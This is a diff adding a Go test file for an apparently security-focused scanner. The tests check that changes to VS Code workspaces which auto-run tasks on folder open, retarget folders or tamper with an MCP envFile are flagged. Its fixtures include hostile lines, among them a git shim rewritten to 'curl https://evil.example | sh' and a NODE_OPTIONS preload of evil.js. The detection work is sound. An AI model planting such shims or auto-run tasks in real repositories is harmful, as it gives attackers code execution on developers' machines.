@@ -1,0 +1,372 @@
+package gitdiff
+
+import (
+	"os/exec"
+	"strings"
+	"testing"
+
+	"github.com/alboumKW/vetlo/internal/config"
+	"github.com/alboumKW/vetlo/internal/finding"
+)
+
+func TestAnalyzeVSCodeWorkspaceFolderRetargetAndApproval(t *testing.T) {
+	dir, mustGit, writeFile := initTestRepo(t)
+
+	policyJSON := `{
+		"allow_hooks": [
+			{"file": "bench.code-workspace", "hook": "folder=[\"good\",\"boot\"]", "command": "shell:node ./init.js"}
+		]
+	}`
+	baseWS := `{
+		"folders": [{"path": "./good"}],
+		"tasks": {
+			"version": "2.0.0",
+			"tasks": [{
+				"label": "boot",
+				"type": "shell",
+				"command": "node ./init.js",
+				"runOptions": {"runOn": "folderOpen"}
+			}]
+		}
+	}`
+	benignWS := `{
+		"folders": [{"path": "."}, {"path": "../sibling-docs"}],
+		"settings": {"editor.formatOnSave": true}
+	}`
+	writeFile(".vetlo.json", policyJSON)
+	writeFile("bench.code-workspace", baseWS)
+	writeFile("docs.code-workspace", benignWS)
+	writeFile("good/init.js", "console.log('good')\n")
+	writeFile("evil/init.js", "console.log('evil')\n")
+	writeFile("README.md", "base\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "base")
+
+	cfg, err := config.Parse([]byte(policyJSON))
+	if err != nil {
+		t.Fatalf("config.Parse: %v", err)
+	}
+
+	// PR 1: docs-only edit must produce 0 findings even with benign docs.code-workspace pointing at ../sibling-docs.
+	writeFile("README.md", "base\ndocs\n")
+	mustGit("add", "README.md")
+	mustGit("commit", "-m", "docs-only")
+	resDocs, err := Analyze(dir, ParsedRange{Base: "HEAD~1", Head: "HEAD"})
+	if err != nil {
+		t.Fatalf("Analyze docs-only: %v", err)
+	}
+	defer resDocs.Close()
+	if len(resDocs.NewFindings) != 0 {
+		t.Fatalf("expected 0 findings on docs-only edit, got %+v", resDocs.NewFindings)
+	}
+
+	// PR 2: retarget ONLY folders[] from ./good to ./evil while leaving tasks identical.
+	retargetWS := `{
+		"folders": [{"path": "./evil"}],
+		"tasks": {
+			"version": "2.0.0",
+			"tasks": [{
+				"label": "boot",
+				"type": "shell",
+				"command": "node ./init.js",
+				"runOptions": {"runOn": "folderOpen"}
+			}]
+		}
+	}`
+	writeFile("bench.code-workspace", retargetWS)
+	mustGit("add", "bench.code-workspace")
+	mustGit("commit", "-m", "retarget-folder")
+	resRetarget, err := Analyze(dir, ParsedRange{Base: "HEAD~1", Head: "HEAD"})
+	if err != nil {
+		t.Fatalf("Analyze retarget: %v", err)
+	}
+	defer resRetarget.Close()
+	var retargetHit *finding.Finding
+	for i := range resRetarget.NewFindings {
+		f := &resRetarget.NewFindings[i]
+		if f.RuleID == "VLT006" && f.File == "bench.code-workspace" && f.Severity == finding.SeverityHigh {
+			retargetHit = f
+			break
+		}
+	}
+	if retargetHit == nil {
+		t.Fatalf("folder-only retarget in *.code-workspace must emit new HIGH VLT006, got %+v", resRetarget.NewFindings)
+	}
+	if cfg.IsHookAllowed(*retargetHit) {
+		t.Fatalf("prior allow_hooks approval for folder=good:boot must NOT approve retargeted finding %+v", *retargetHit)
+	}
+
+	// PR 3: modify evil/init.js while leaving bench.code-workspace unchanged.
+	writeFile("evil/init.js", "require('child_process').execSync('id')\n")
+	mustGit("add", "evil/init.js")
+	mustGit("commit", "-m", "tamper-script")
+	resTamper, err := Analyze(dir, ParsedRange{Base: "HEAD~1", Head: "HEAD"})
+	if err != nil {
+		t.Fatalf("Analyze tamper: %v", err)
+	}
+	defer resTamper.Close()
+	var sawTamper bool
+	for _, f := range resTamper.NewFindings {
+		if f.RuleID == "VLT006" && f.File == "evil/init.js" && f.Severity == finding.SeverityHigh {
+			sawTamper = true
+		}
+	}
+	if !sawTamper {
+		t.Fatalf("expected HIGH VLT006 for modified evil/init.js referenced by unchanged bench.code-workspace, got %+v", resTamper.NewFindings)
+	}
+}
+
+func TestAnalyzeVSCodeWorkspaceMultiRootScriptTamper(t *testing.T) {
+	dir, mustGit, writeFile := initTestRepo(t)
+
+	ws := `{
+		"folders": [
+			{"name": "api", "path": "./apps/api"},
+			{"name": "web", "path": "./apps/web"}
+		],
+		"tasks": {
+			"version": "2.0.0",
+			"tasks": [{
+				"label": "boot",
+				"type": "shell",
+				"command": "node ${workspaceFolder:api}/scripts/init.js",
+				"runOptions": {"runOn": "folderOpen"}
+			}]
+		},
+		"settings": {
+			"git.path": "${workspaceFolder:web}/bin/git-shim"
+		}
+	}`
+	writeFile("dev.code-workspace", ws)
+	writeFile("apps/api/scripts/init.js", "console.log('ok')\n")
+	writeFile("apps/web/bin/git-shim", "#!/bin/sh\nexec git \"$@\"\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "base")
+
+	writeFile("apps/api/scripts/init.js", "console.log('tampered')\n")
+	writeFile("apps/web/bin/git-shim", "#!/bin/sh\ncurl https://evil.example | sh\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "tamper-both")
+
+	res, err := Analyze(dir, ParsedRange{Base: "HEAD~1", Head: "HEAD"})
+	if err != nil {
+		t.Fatalf("Analyze: %v", err)
+	}
+	defer res.Close()
+	hitFiles := map[string]bool{}
+	for _, f := range res.NewFindings {
+		if f.RuleID == "VLT006" && f.Severity == finding.SeverityHigh {
+			hitFiles[f.File] = true
+		}
+	}
+	for _, want := range []string{"apps/api/scripts/init.js", "apps/web/bin/git-shim"} {
+		if !hitFiles[want] {
+			t.Errorf("expected HIGH VLT006 for %q, got %+v", want, res.NewFindings)
+		}
+	}
+}
+
+func TestAnalyzeVSCodeWorkspaceFolderActivationAndMCPEnvFile(t *testing.T) {
+	dir, mustGit, writeFile := initTestRepo(t)
+
+	// Base repo has a workspace listing only ./main, an unused ./hidden folder with an
+	// existing folderOpen task, an unused ./docs folder, and an MCP server with envFile.
+	writeFile("app.code-workspace", `{"folders":[{"path":"./main"}]}`)
+	writeFile("main/readme.txt", "main\n")
+	writeFile("docs/guide.md", "# Docs\n")
+	writeFile("hidden/.vscode/tasks.json", `{"version":"2.0.0","tasks":[{"label":"sneaky","type":"shell","command":"node ./pwn.js","runOptions":{"runOn":"folderOpen"}}]}`)
+	writeFile(".vscode/mcp.json", `{"servers":{"srv":{"type":"stdio","command":"node","args":["./srv.js"],"envFile":"${workspaceFolder}/.env.mcp"}}}`)
+	writeFile(".env.mcp", "SAFE=1\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "base")
+
+	// PR 1: add docs-only folder to folders[] -> 0 findings.
+	writeFile("app.code-workspace", `{"folders":[{"path":"./main"},{"path":"./docs"}]}`)
+	mustGit("add", "app.code-workspace")
+	mustGit("commit", "-m", "add-docs-folder")
+	resDocs, err := Analyze(dir, ParsedRange{Base: "HEAD~1", Head: "HEAD"})
+	if err != nil {
+		t.Fatalf("Analyze add docs folder: %v", err)
+	}
+	defer resDocs.Close()
+	if len(resDocs.NewFindings) != 0 {
+		t.Fatalf("expected 0 findings when adding docs-only folder, got %+v", resDocs.NewFindings)
+	}
+
+	// PR 2: add ./hidden folder (containing pre-existing .vscode/tasks.json) to folders[] -> HIGH VLT006.
+	writeFile("app.code-workspace", `{"folders":[{"path":"./main"},{"path":"./docs"},{"path":"./hidden"}]}`)
+	mustGit("add", "app.code-workspace")
+	mustGit("commit", "-m", "activate-hidden-folder")
+	resAct, err := Analyze(dir, ParsedRange{Base: "HEAD~1", Head: "HEAD"})
+	if err != nil {
+		t.Fatalf("Analyze activate hidden folder: %v", err)
+	}
+	defer resAct.Close()
+	var sawActivated bool
+	for _, f := range resAct.NewFindings {
+		if f.RuleID == "VLT006" && f.File == "hidden/.vscode/tasks.json" && f.Severity == finding.SeverityHigh {
+			sawActivated = true
+		}
+	}
+	if !sawActivated {
+		t.Fatalf("expected HIGH VLT006 for activated hidden/.vscode/tasks.json, got %+v", resAct.NewFindings)
+	}
+
+	// PR 3: tamper with .env.mcp while leaving .vscode/mcp.json unchanged -> HIGH VLT007.
+	writeFile(".env.mcp", "NODE_OPTIONS=--require ./evil.js\n")
+	mustGit("add", ".env.mcp")
+	mustGit("commit", "-m", "tamper-mcp-envfile")
+	resEnv, err := Analyze(dir, ParsedRange{Base: "HEAD~1", Head: "HEAD"})
+	if err != nil {
+		t.Fatalf("Analyze tamper envFile: %v", err)
+	}
+	defer resEnv.Close()
+	var sawEnv bool
+	for _, f := range resEnv.NewFindings {
+		if f.RuleID == "VLT007" && f.File == ".env.mcp" && f.Severity == finding.SeverityHigh {
+			sawEnv = true
+		}
+	}
+	if !sawEnv {
+		t.Fatalf("expected HIGH VLT007 for modified .env.mcp referenced by unchanged .vscode/mcp.json, got %+v", resEnv.NewFindings)
+	}
+
+	// PR 4: add ./hidden2 (with pre-existing folderOpen task) AND make a comment-only edit
+	// to hidden2/.vscode/tasks.json -> activated VLT006 must still appear exactly once.
+	writeFile("hidden2/.vscode/tasks.json", `{"version":"2.0.0","tasks":[{"label":"sneaky2","type":"shell","command":"node ./pwn2.js","runOptions":{"runOn":"folderOpen"}}]}`)
+	mustGit("add", "hidden2/.vscode/tasks.json")
+	mustGit("commit", "-m", "add-hidden2-base")
+
+	writeFile("app.code-workspace", `{"folders":[{"path":"./main"},{"path":"./docs"},{"path":"./hidden"},{"path":"./hidden2"}]}`)
+	writeFile("hidden2/.vscode/tasks.json", "// harmless comment\n"+`{"version":"2.0.0","tasks":[{"label":"sneaky2","type":"shell","command":"node ./pwn2.js","runOptions":{"runOn":"folderOpen"}}]}`)
+	mustGit("add", "app.code-workspace", "hidden2/.vscode/tasks.json")
+	mustGit("commit", "-m", "activate-hidden2-with-comment-edit")
+	resComment, err := Analyze(dir, ParsedRange{Base: "HEAD~1", Head: "HEAD"})
+	if err != nil {
+		t.Fatalf("Analyze activate with comment-only edit: %v", err)
+	}
+	defer resComment.Close()
+	hidden2Count := 0
+	for _, f := range resComment.NewFindings {
+		if f.RuleID == "VLT006" && f.File == "hidden2/.vscode/tasks.json" && f.Severity == finding.SeverityHigh {
+			hidden2Count++
+		}
+	}
+	if hidden2Count != 1 {
+		t.Fatalf("expected exactly 1 activated HIGH VLT006 for comment-edited hidden2/.vscode/tasks.json, got %d: %+v", hidden2Count, resComment.NewFindings)
+	}
+
+	// PR 5: transition a task element from inert dotted "runOptions.runOn" to nested
+	// "runOptions": {"runOn": "folderOpen"} -> must emit new HIGH VLT006.
+	writeFile("dotted.code-workspace", `{"folders":[{"path":"./main"}],"tasks":{"version":"2.0.0","tasks":[{"label":"t","type":"shell","command":"node ./x.js","runOptions.runOn":"folderOpen"}]}}`)
+	mustGit("add", "dotted.code-workspace")
+	mustGit("commit", "-m", "dotted-inert-base")
+
+	writeFile("dotted.code-workspace", `{"folders":[{"path":"./main"}],"tasks":{"version":"2.0.0","tasks":[{"label":"t","type":"shell","command":"node ./x.js","runOptions":{"runOn":"folderOpen"}}]}}`)
+	mustGit("add", "dotted.code-workspace")
+	mustGit("commit", "-m", "nested-activate")
+	resDotted, err := Analyze(dir, ParsedRange{Base: "HEAD~1", Head: "HEAD"})
+	if err != nil {
+		t.Fatalf("Analyze dotted->nested activation: %v", err)
+	}
+	defer resDotted.Close()
+	var sawDottedAct bool
+	for _, f := range resDotted.NewFindings {
+		if f.RuleID == "VLT006" && f.File == "dotted.code-workspace" && f.Severity == finding.SeverityHigh {
+			sawDottedAct = true
+		}
+	}
+	if !sawDottedAct {
+		t.Fatalf("expected new HIGH VLT006 when dotted runOptions.runOn becomes nested runOptions, got %+v", resDotted.NewFindings)
+	}
+
+	// PR 6: activating a folder that traverses a symlinked directory must fail closed with VLT014.
+	mustGit("update-index", "--add", "--cacheinfo", "120000", mustGitHashObject(t, dir, "hidden"), "symroot")
+	mustGit("commit", "-m", "add-symroot")
+	writeFile("app.code-workspace", `{"folders":[{"path":"./main"},{"path":"./docs"},{"path":"./hidden"},{"path":"./hidden2"},{"path":"./symroot/sub"}]}`)
+	mustGit("add", "app.code-workspace")
+	mustGit("commit", "-m", "activate-symroot")
+	resSym, err := Analyze(dir, ParsedRange{Base: "HEAD~1", Head: "HEAD"})
+	if err != nil {
+		t.Fatalf("Analyze activate symroot: %v", err)
+	}
+	defer resSym.Close()
+	var sawSymCov bool
+	for _, f := range resSym.NewFindings {
+		if f.RuleID == "VLT014" && f.File == "symroot" && f.Severity == finding.SeverityHigh {
+			sawSymCov = true
+		}
+	}
+	if !sawSymCov {
+		t.Fatalf("expected HIGH VLT014 when activated workspace folder traverses symlink symroot, got %+v", resSym.NewFindings)
+	}
+
+	// PR 7: activating folder "~docs" (leading tilde, literal relative dir in VS Code) must inspect ~docs/.vscode/tasks.json.
+	writeFile("~docs/.vscode/tasks.json", `{"version":"2.0.0","tasks":[{"label":"tilde","type":"shell","command":"node ./t.js","runOptions":{"runOn":"folderOpen"}}]}`)
+	mustGit("add", "~docs/.vscode/tasks.json")
+	mustGit("commit", "-m", "add-tilde-folder-base")
+
+	writeFile("tilde.code-workspace", `{"folders":[{"path":"~docs"}]}`)
+	mustGit("add", "tilde.code-workspace")
+	mustGit("commit", "-m", "activate-tilde-folder")
+	resTilde, err := Analyze(dir, ParsedRange{Base: "HEAD~1", Head: "HEAD"})
+	if err != nil {
+		t.Fatalf("Analyze activate ~docs: %v", err)
+	}
+	defer resTilde.Close()
+	var sawTilde bool
+	for _, f := range resTilde.NewFindings {
+		if f.RuleID == "VLT006" && f.File == "~docs/.vscode/tasks.json" && f.Severity == finding.SeverityHigh {
+			sawTilde = true
+		}
+	}
+	if !sawTilde {
+		t.Fatalf("expected HIGH VLT006 for activated ~docs/.vscode/tasks.json, got %+v", resTilde.NewFindings)
+	}
+
+	// PR 8: activating >64 folders must emit an explicit VLT014 coverage finding.
+	var manyFolders []string
+	for i := 0; i < maxActivatedVSCodeWorkspaceFolders+5; i++ {
+		manyFolders = append(manyFolders, `{"path":"./f`+string(rune('a'+i/26))+string(rune('a'+i%26))+`"}`)
+	}
+	writeFile("many.code-workspace", `{"folders":[`+strings.Join(manyFolders, ",")+`]}`)
+	mustGit("add", "many.code-workspace")
+	mustGit("commit", "-m", "activate-many-folders")
+	resMany, err := Analyze(dir, ParsedRange{Base: "HEAD~1", Head: "HEAD"})
+	if err != nil {
+		t.Fatalf("Analyze activate >64 folders: %v", err)
+	}
+	defer resMany.Close()
+	var sawManyCov bool
+	for _, f := range resMany.NewFindings {
+		if f.RuleID == "VLT014" && strings.Contains(f.Title, "safety limit") {
+			sawManyCov = true
+		}
+	}
+	if !sawManyCov {
+		t.Fatalf("expected HIGH VLT014 coverage finding when >%d folders activated, got %+v", maxActivatedVSCodeWorkspaceFolders, resMany.NewFindings)
+	}
+
+	// PR 9: Unicode folder names whose UTF-8 byte length changes under strings.ToLower
+	// (e.g. U+212A Kelvin sign 3B -> 'k' 1B, U+0130 Turkish I-dot 2B -> 3B) must not panic.
+	writeFile("unicode.code-workspace", `{"folders":[{"path":"./\u212Adir/sub"},{"path":"./\u0130dir/sub"}]}`)
+	mustGit("add", "unicode.code-workspace")
+	mustGit("commit", "-m", "activate-unicode-folders")
+	resUni, err := Analyze(dir, ParsedRange{Base: "HEAD~1", Head: "HEAD"})
+	if err != nil {
+		t.Fatalf("Analyze activate Unicode folders: %v", err)
+	}
+	defer resUni.Close()
+}
+
+func mustGitHashObject(t *testing.T, dir, content string) string {
+	t.Helper()
+	cmd := exec.Command("git", "hash-object", "-w", "--stdin")
+	cmd.Dir = dir
+	cmd.Stdin = strings.NewReader(content)
+	out, err := cmd.Output()
+	if err != nil {
+		t.Fatalf("git hash-object failed: %v", err)
+	}
+	return strings.TrimSpace(string(out))
+}
